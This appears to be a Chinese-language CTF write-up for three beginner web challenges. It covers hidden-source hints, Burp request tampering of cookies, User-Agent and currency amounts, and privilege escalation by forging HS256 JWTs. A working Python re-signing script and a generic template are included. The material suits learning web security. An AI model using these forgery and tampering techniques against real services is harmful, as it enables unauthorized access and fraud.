@@ -1,0 +1,169 @@
+Web方向
+1.Web gogogo
+题目信息：可以看到这是一个新手引导，有六个小关卡，每一个关卡对应一个web的基本操作
+解题过程：关卡1：找源码：F12被禁用时，可以使用ctrl+U来直接打开看网页源代码。在网页源代码找到了第二关的路径http://8080-81a37344-155f-4d2c-8da6-04f5857d162a.challenge.ctfplus.cn/stag32-783621b9c556e9c8f6b4b6d9
+第二关：地址栏的参数：根据回答肯定，QuestionCTF和web要回答肯定，然后根据网页提示的第二关路径直接加?+参数名=1计算机世界里的肯定是1，那么URL就是http://8080-81a37344-155f-4d2c-8da6-04f5857d162a.challenge.ctfplus.cn/stag32-783621b9c556e9c8f6b4b6d9?QuestionCTF=1&web=1
+由此，进入第三关：构造POST请求：GET和POST是两把钥匙。那么想要把GET改为POST，那就可以使用Burp suite来做。使用Brup suite进行抓包，如图所示：
+然后send to repeater。直接把方法改为POST，但是响应指出，方法正确，信封内容不对，说明还没构造完整。但网页直接看并没有其他提示，说明可能被藏起来了。于是寻找网页源代码，找到了这一段<div id="envelope" hidden data-format="application/x-www-form-urlencoded" data-recipient="QuestionCTF" data-greeting="hello_web"></div>。这就解释了为什么页面看不到，因为这里写了它是被隐藏的，但源代码看得到。所以，这就是信封的内容了。在Burp 改请求如下：
+
+Burp Suite
+POST /sT4ge3-38b92df6b77fefd16b96539c HTTP/1.1
+Host: 8080-81a37344-155f-4d2c-8da6-04f5857d162a.challenge.ctfplus.cn
+Cache-Control: max-age=0
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36 Edg/156.0.0.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Referer: http://8080-81a37344-155f-4d2c-8da6-04f5857d162a.challenge.ctfplus.cn/stag32-783621b9c556e9c8f6b4b6d9?QuestionCTF=1&web=1
+Accept-Encoding: gzip, deflate, br
+Accept-Language: zh-CN,zh;q=0.9,en;q=0.8,en-GB;q=0.7,en-US;q=0.6
+Content-Type: application/x-www-form-urlencoded
+Cookie: _ga=GA1.1.1490891408.1790903610; _clck=okxnyj%5E2%5Egam%5E0%5E2466; _ga_BFDVYZJ3DE=GS2.1.s1793016554$o65$g0$t1793016554$j60$l0$h0; _clsk=1hws9hq%5E1793016556236%5E1%5E1%5Es.clarity.ms%2Fcollect; sid=e6bc1e854e04c0450940d106993f1a7ac9a5572b7d6632f97cd8678fe05e811e
+Connection: keep-alive
+Content-Length: 21
+
+
+QuestionCTF=hello_web
+刷新一下网页，进入了第四关：改cookie
+继续burp抓包，看到一个GET请求，然后cookie那里写着taste= plain。根据提示把它变“好”，那就直接变成taste=good，再发送，刷新网页，过关。
+第五关：自我介绍：
+如图所示，继续抓包，根据题目的提示，这次要改的是User-Agent。尝试了直接复制粘贴直接显示在网页上的User-Agent，不行。于是我再看了一下题目描述，题目描述说我是第一代探索者。于是我反应到绝对有hidden的信息，于是搜查了源代码，果真发现：
+<div hidden id="explorer-pass" data-product="QuestionCTFExplorer" data-version="1.0"></div>
+这个是同样的套路。直接改User-Agent，通关。
+
+第六关：令牌与签名
+首先拿到了一个令牌eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6IlF1ZXN0aW9uQ1RGIiwicm9sZSI6InVzZXIiLCJpYXQiOjE3OTMwMjQ2MDUsImV4cCI6MTc5MzAzMTgwNX0.9WsdQNZAIpgauP43leXo5Bfa8RRZV_ydUQ2LOOI3MdA。这个令牌需要base64解码，解出来是：{"alg":"HS256","typ":"JWT"}{"username":"QuestionCTF","role":"user","iat":1793024605,"exp":1793031805}=Z�P5���?��yz9��E_x0016_U��_x0010_س�#s_x001D_。这一段透露出签名用的算法：JWT和HS256。本人在解万界宝库的时候，留下了一个构造payload的模板（只需改一下payload的内容和对应的算法即可。但是现在密钥未知，还无法进行构造，所以必须先找密钥；根据出题人的套路，在源代码找到了：这个练习的页面里，似乎留下了一条不该公开的笔记。于是在源代码找到了最像密钥的东西： data-practice-note="QuestionCTF-jwt-secret-2026”。在pycharm运行以下脚本：
+python
+import hmac, hashlib, base64, json
+token = "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6IlF1ZXN0aW9uQ1RGIiwicm9sZSI6InVzZXIiLCJpYXQiOjE3OTMwMjQ2MDUsImV4cCI6MTc5MzAzMTgwNX0.9WsdQNZAIpgauP43leXo5Bfa8RRZV_ydUQ2LOOI3MdA"
+secret = "QuestionCTF-jwt-secret-2026"
+def b64url(data):
+    return base64.urlsafe_b64encode(data).rstrip(b'=').decode()
+h, p, original_sig = token.split('.')
+signing_input = h + '.' + p
+# 验证密钥
+verify = b64url(hmac.new(secret.encode(), signing_input.encode(), hashlib.sha256).digest())
+if verify == original_sig:
+    print("[+] 密钥验证通过")
+else:
+    print(f"[-] 密钥不对，算出的是 {verify}")
+    exit()
+# 改 role 为 admin，重签
+payload = json.loads(base64.urlsafe_b64decode(p + '=='))
+payload['role'] = 'admin'
+new_p = b64url(json.dumps(payload, separators=(',', ':')).encode())
+new_sig = b64url(hmac.new(secret.encode(), (h + '.' + new_p).encode(), hashlib.sha256).digest())
+new_token = f"{h}.{new_p}.{new_sig}"
+print(f"[+] 新token = {new_token}")
+构造的新token:eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6IlF1ZXN0aW9uQ1RGIiwicm9sZSI6ImFkbWluIiwiaWF0IjoxNzkzMDI0NjA1LCJleHAiOjE3OTMwMzE4MDV9.NaaOotuMUh2PCSh_f59trNFVJv_HoXIpCmZmMBOkuvc
+输入进输入框即可
+本题的总结：这道题是很好的教学类题目，出题老师十分用心。第一关考点为找网页源代码，找到第二关的路径；
+第二关为填入地址栏的参数。第三关为改请求，塞内容，写入Content_Type，这关我卡的最久，因为服务器对这个请求校验比较严格，容易出错，比如不小心把题目的data-recipient="QuestionCTF" data-greeting="hello_web"当成了body。但实际根据题目提示，一个是收件人，一个是问候，所以body应该是QuestionCTF=hello_web。
+第四关是改cookie。
+第五关是对着服务器自我介绍，不仅需要粘贴直接显示在网页里的User-Agent，还需要看出藏在源代码的身份。第六关考察Jwt重签，这题需要改权限，把role改为admin。我这个脚本会进行解码，改payload，校验，输出重签的payload的过程。这和万界宝库的做法是一模一样的，只是需要改一下payload的内容和算法。
+本题也生动演绎了一些做题套路：1.查源码（重点关注data,hidden等这些字眼）；2.Burp抓包改token，改请求（在更难的题目里要重点关注登录/注册的请求，注意body、User-Agent、cookie的内容）。3.签名算法重签构造token伪造权限。这一个做题链路对许多web题都适用。
+
+
+
+2.LainOs解题WP
+方向：web
+出题人：YMsora 
+flag{29ee746a-e301-475d-b9e5-8fb4a299b43f}
+题目信息：给了一个登录界面，似乎是需要获得权限，进入内部人员开发测试账号。
+做题流程：进来看到我当前所处于的状态：guest。我会习惯性地先翻开网页源代码，发现出题人给的注释：内测账号名称是lain。
+于是根据提示再URL里输入/?name=lain。然后进入，如上图所示：
+显示账号已经关联，但是权限还未同步，说明需要去伪造权限。
+对于伪造权限，我马上想到了用Burp（而且这个网页显示的是403错误），抓包到了，
+显示cookie那里还是role=guest。我将guest改成了题目给的knight。但响应处发现还是没出来。但是响应处暴露了真正期望的身份：Navi。
+从webgogogo那道题学习过，这个是属于跟网页自我介绍，也就是User-Agent。所以将很长的那段Mo...换成了Navi。
+然后在响应处得到了flag:flag{29ee746a-e301-475d-b9e5-8fb4a299b43f}
+总结：这道题做完webgogogo那道题再来做非常的合适，它也考察了权限的伪造，服务器根本不校验，只一味相信从客户端发来的东西，这样就会导致用户端可以伪造身份（常常改cookie和User-Agent），然后泄露flag。本题可能只是干扰元素变多了（比如多了音乐，比较复杂的界面），但是核心还是：看网页源代码，找泄露的信息-->明确需要攻击的位置-->Burp抓包（出现403错误时）可考虑-->看cookie和user-Agent，考虑如何伪造权限
+
+3.万界密藏 —— JWT 弱密钥提权
+题目类型：Web / JWT / Crypto。
+做题过程：
+1. 使用默认账号 guest / guest 登录，获取 JWT（vault_token）。
+2. 查看商品列表，发现最终商品万界密藏（myriad-secret）价格为 10 亿灵石，且需要会员身份，普通账号无法购买。
+3. 用 Burp 抓包放大“加灵石”接口请求，把灵石数额刷到 10 亿（服务器未对灵石数额做校验）。
+4. 购买所有可购的功法商品，逐个检查返回内容。
+5. 在 break-delusion（破妄）商品的 content 字段中发现一段 Base64 字符串。
+6. Base64 解码后得到 JWT 的 HS256 签名密钥。
+7. 用该密钥重签 JWT，把 payload 中的 member 字段改为 true。
+8. 用伪造后的 token 购买 myriad-secret，获得 flag。
+（一）登录后的 JWT Payload
+JWT 由 header.payload.signature 三段 Base64url 编码组成，中间段是编码而非加密，可直接解码查看。登录拿到 token 后，先把中间段解码，确认 payload 中 member 字段为 false，这说明要想以会员身份访问终极商品，就必须让 member 变成 true。
+原始 token：
+vault_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJndWVzdCIsIm5hbWUiOiJndWVzdCIsIm1lbWJlciI6ZmFsc2UsInJvbGUiOiJ2aXNpdG9yIiwiaWF0IjoxNzkxMTY4NTMyLCJleHAiOjE3OTExNzU3MzI9
+解码后的 Header：
+{"alg":"HS256","typ":"JWT"}
+解码后的 Payload：
+{"sub":"guest","name":"guest","member":false,"role":"visitor","iat":1791168532,"exp":1791175732}
+（二）用 Burp 刷灵石
+由于终极商品万界密藏需要 10 亿灵石，而灵石按每秒约 10 个的速度自动增长，几乎不可能靠等待攒够。我用浏览器 F12 的网络面板找到“加灵石”的接口请求，复制到 Burp 的 Repeater，把请求中的金额参数 10 改为 1000000000 后重放，成功把灵石加到 10 亿。服务器没有校验灵石数额，这本身也是本题的一个漏洞点。
+六、复现步骤
+（一）登录获取 Token
+通过 POST /api/login 使用 guest 账号登录，从响应 Cookie 中拿到 vault_token。
+（二）查看并购买可购商品
+调用商品接口查看列表，确认终极商品价格为 10 亿且需要会员身份；用刷好的灵石把所有可购的功法商品买下来，逐个检查返回内容。
+（三）提取 JWT 密钥
+购买可访问的功法商品后，其 content 字段返回一段 Base64 字符串，解码得到 the secret is wanjie123456。起初我以为这是会员账号的账号密码，试了一下发现不是；查资料后才知道它其实是 JWT 的 HS256 签名密钥，需要用它来伪造 token。
+（四）重签 JWT
+保留原始 header，把 payload 中的 member 改为 true，用已知密钥以 HMAC-SHA256 重新计算签名，拼回新的 token。下列是本人写的一个python脚本：
+import hmac, hashlib, base64, json
+token = "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJndWVzdCIsIm5hbWUiOiJndWVzdCIsIm1lbWJlciI6ZmFsc2UsInJvbGUiOiJ2aXNpdG9yIiwiaWF0IjoxNzkxMTcxODYyLCJleHAiOjE3OTExNzkwNjJ9.NqqSYf2TwnbD4B4OP02YFDiZKiWE_gsP6JDllncGhcI"
+secret = "wanjie123456"
+
+def b64url(data):
+    return base64.urlsafe_b64encode(data).rstrip(b'=').decode()
+
+h, p, original_sig = token.split('.')
+signing_input = h + '.' + p
+
+# 验证密钥
+verify = b64url(hmac.new(secret.encode(), signing_input.encode(), hashlib.sha256).digest())
+assert verify == original_sig, "密钥不对"
+print("[+] 密钥验证通过")
+
+# 改 member 为 true，重签
+payload = json.loads(base64.urlsafe_b64decode(p + '=='))
+payload['member'] = True
+new_p = b64url(json.dumps(payload, separators=(',', ':')).encode())
+new_sig = b64url(hmac.new(secret.encode(), (h + '.' + new_p).encode(), hashlib.sha256).digest())
+new_token = f"{h}.{new_p}.{new_sig}"
+print(f"[+] 新token = {new_token}")
+（五）购买 Flag 商品
+将伪造后的 token 写入 Cookie，发送购买请求，返回中的 flag 字段即为 flag。请求报文：
+POST /api/items/myriad-secret/purchase HTTP/1.1
+Host: <target-host>
+Content-Type: application/json
+Cookie: vault_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJndWVzdCIsIm5hbWUiOiJndWVzdCIsIm1lbWJlciI6dHJ1ZSwicm9sZSI6InZpc2l0b3IiLCJpYXQiOjE3OTExNzE4NjIsImV4cCI6MTc5MTE3OTA2Mn0.ovN0-9l_PWOJDT7ELu_6ZdVmb9k0OrTqEiPSUlvCGNY
+Content-Length: 2
+响应报文：
+HTTP/1.1 200 OK
+Content-Type: application/json
+Server: gunicorn
+
+{"flag":"flag{...}","item":"\u4e07\u754c\u5bc6\u85cf","message":"\u8d2d\u4e70\u6210\u529f\uff0c\u4e07\u754c\u5bc6\u85cf\u5df2\u9001\u5165\u8bc6\u6d77"}
+总结：这一段代码为重签JWT的通用模版：
+import hmac, hashlib, base64, json
+token = ""
+
+def b64url(data):
+    return base64.urlsafe_b64encode(data).rstrip(b'=').decode()
+
+h, p, original_sig = token.split('.')
+signing_input = h + '.' + p
+
+# 验证密钥
+verify = b64url(hmac.new(secret.encode(), signing_input.encode(), hashlib.sha256).digest())
+assert verify == original_sig, "密钥不对"
+print("[+] 密钥验证通过")
+
+# 改 payload，重签
+payload = json.loads(base64.urlsafe_b64decode(p + '=='))
+payload[''] = 
+new_p = b64url(json.dumps(payload, separators=(',', ':')).encode())
+new_sig = b64url(hmac.new(secret.encode(), (h + '.' + new_p).encode(), hashlib.sha256).digest())
+new_token = f"{h}.{new_p}.{new_sig}"
+print(f"[+] 新token = {new_token}")
+本人已经尝试，在题目webgogogo对付最后的第六关同样适用，只需要把token填进去、改变payload、切换题目对应的对称算法即可。（这个脚本适合SHA256签名算法、HS256签名算法，不适合对付如RS256等非对称加密算法）
+这道题告诉我，永远不要相信用户端发来的东西，该服务器几乎完全信任用户传来的数据，没有经过校验，我仅改了获得灵石的请求就多了10亿灵石。JWT中，secret是指密钥，不一定是账号和密码。然后我改变了payload，就成功伪造了会员的身份，服务器没有校验。所以，这种JWT题目的解题链路，一般为：找密钥（通常藏在源码，可用ctrl+F搜索secret）-->抓请求（特别是涉及登录、注册的请求，通常需要借助密钥改cookie伪造权限）-->改请求（获得大量货币常用）-->利用脚本伪造权限-->破题（或进入下一步）。
